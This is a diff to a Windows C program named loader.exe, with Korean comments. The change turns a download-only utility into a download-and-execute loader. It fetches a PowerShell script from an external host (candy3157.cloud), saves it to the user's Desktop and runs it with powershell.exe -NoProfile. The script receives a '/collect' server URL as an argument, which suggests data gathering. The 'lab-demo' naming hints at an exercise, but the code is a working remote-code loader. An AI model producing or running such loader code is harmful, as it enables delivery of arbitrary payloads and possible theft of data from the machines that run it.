@@ -15,16 +15,19 @@
 #pragma comment(lib, "ole32.lib")
 
 #ifndef LOADER_URL
-#define LOADER_URL L"https://candy3157.cloud/downloads/test.com"
+#define LOADER_URL L"https://candy3157.cloud/downloads/run-lab-demo.ps1"
 #endif
 
 static const wchar_t *kUrl          = LOADER_URL;
+
+/* 다운로드한 스크립트에 전달할 인자. */
+static const wchar_t *kScriptArgs   = L"-ServerUrl \"http://192.168.0.2:9000/collect\"";
 
 #ifndef ALLOW_HTTP
 #define ALLOW_HTTP 0
 #endif
 
-/* stdout/stderr 공통 출력. 콘솔이면 WriteConsoleW, 리디렉션이면 UTF-8. */
+/* 콘솔이면 WriteConsoleW, 리디렉션이면 UTF-8. */
 static void emit(HANDLE h, const wchar_t *fmt, va_list ap)
 {
     wchar_t buf[2048];
@@ -42,16 +45,7 @@ static void emit(HANDLE h, const wchar_t *fmt, va_list ap)
     }
 }
 
-/* 결과(다운로드된 파일 경로)는 stdout 으로만 출력 */
-static void out(const wchar_t *fmt, ...)
-{
-    va_list ap;
-    va_start(ap, fmt);
-    emit(GetStdHandle(STD_OUTPUT_HANDLE), fmt, ap);
-    va_end(ap);
-}
-
-/* 진행/오류 메시지는 stderr 로 (stdout 은 경로 한 줄만 유지) */
+/* 진행/오류 메시지는 stderr 로 출력한다. */
 static void err(const wchar_t *fmt, ...)
 {
     va_list ap;
@@ -223,13 +217,91 @@ done:
     return ok;
 }
 
+static void usage(void)
+{
+    err(L"사용법: loader.exe [--plan]\n");
+    err(L"  (옵션 없음)  내려받은 PowerShell 스크립트 실행\n");
+    err(L"  --plan      내려받은 뒤 실행 예정 명령만 출력\n");
+}
 
-int wmain(void)
+/* --plan: 실행하지 않고 예정 명령만 보여준다. */
+static void print_plan(const wchar_t *scriptPath, const wchar_t *workDir)
+{
+    err(L"\n[*] 실행 계획 (--plan: 실제로 실행하지 않음)\n");
+    err(L"    스크립트  : %s\n", scriptPath);
+    err(L"    작업 폴더 : %s\n", workDir);
+    err(L"    예정 명령 : powershell.exe -NoProfile -File \"%s\" %s\n",
+        scriptPath, kScriptArgs);
+}
+
+/* 다운로드한 .ps1을 PowerShell로 실행하고 종료 코드를 돌려준다. */
+static BOOL run_script(const wchar_t *scriptPath, const wchar_t *workDir,
+                       DWORD *exitCode)
+{
+    wchar_t exe[MAX_PATH] = { 0 };
+    wchar_t cmd[MAX_PATH * 2 + 512] = { 0 };
+    STARTUPINFOW si = { 0 };
+    PROCESS_INFORMATION pi = { 0 };
+    DWORD waitResult;
+    UINT n;
+    BOOL ok = FALSE;
+
+    n = GetSystemDirectoryW(exe, ARRAYSIZE(exe));
+    if (!n || n >= ARRAYSIZE(exe) ||
+        FAILED(StringCchCatW(exe, ARRAYSIZE(exe),
+                             L"\\WindowsPowerShell\\v1.0\\powershell.exe")) ||
+        FAILED(StringCchPrintfW(cmd, ARRAYSIZE(cmd),
+                                L"\"%s\" -NoProfile -File \"%s\" %s",
+                                exe, scriptPath, kScriptArgs))) {
+        err(L"[!] PowerShell 명령 구성 실패\n");
+        return FALSE;
+    }
+
+    si.cb = sizeof(si);
+    if (!CreateProcessW(exe, cmd, NULL, NULL, FALSE, 0, NULL, workDir,
+                        &si, &pi)) {
+        err(L"[!] PowerShell 실행 실패 (%lu)\n", GetLastError());
+        return FALSE;
+    }
+
+    waitResult = WaitForSingleObject(pi.hProcess, INFINITE);
+    if (waitResult == WAIT_OBJECT_0) {
+        if (GetExitCodeProcess(pi.hProcess, exitCode)) {
+            ok = TRUE;
+        } else {
+            err(L"[!] 종료 코드 조회 실패 (%lu)\n", GetLastError());
+        }
+    } else {
+        err(L"[!] PowerShell 종료 대기 실패 (%lu)\n", GetLastError());
+    }
+
+    CloseHandle(pi.hThread);
+    CloseHandle(pi.hProcess);
+    return ok;
+}
+
+
+int wmain(int argc, wchar_t **argv)
 {
     wchar_t dir[MAX_PATH]      = { 0 };
     wchar_t dest[MAX_PATH]     = { 0 };
     wchar_t name[MAX_PATH]     = { 0 };
     wchar_t *q;
+    BOOL plan = FALSE;
+    int i;
+
+    for (i = 1; i < argc; i++) {
+        if (wcscmp(argv[i], L"--plan") == 0) {
+            plan = TRUE;
+        } else if (wcscmp(argv[i], L"--help") == 0 || wcscmp(argv[i], L"-h") == 0) {
+            usage();
+            return 0;
+        } else {
+            err(L"[!] 알 수 없는 옵션: %s\n", argv[i]);
+            usage();
+            return 2;
+        }
+    }
 
     /* 저장 위치 = 현재 사용자의 바탕화면(Desktop) */
     if (!desktop_dir(dir, ARRAYSIZE(dir))) {
@@ -245,7 +317,7 @@ int wmain(void)
     StringCchCopyW(name, ARRAYSIZE(name), PathFindFileNameW(kUrl));
     q = StrStrIW(name, L"?");
     if (q) *q = L'\0';
-    if (!*name) StringCchCopyW(name, ARRAYSIZE(name), L"Payload.exe");
+    if (!*name) StringCchCopyW(name, ARRAYSIZE(name), L"downloaded.ps1");
 
     StringCchPrintfW(dest, ARRAYSIZE(dest), L"%s\\%s", dir, name);
 
@@ -266,7 +338,15 @@ int wmain(void)
     }
     err(L"[*] 크기 : %lu bytes\n", size);
 
-    /* 실행하지 않고, 다운로드된 파일의 전체 경로를 stdout 한 줄로 출력한다. */
-    out(L"%s\n", dest);
-    return 0;
+    if (plan) {
+        print_plan(dest, dir);
+        return 0;
+    }
+
+    DWORD exitCode = 0;
+    err(L"[*] PowerShell 스크립트 실행 중...\n");
+    if (!run_script(dest, dir, &exitCode))
+        return 1;
+    err(L"[*] PowerShell 종료 코드: %lu\n", exitCode);
+    return (int)exitCode;
 }
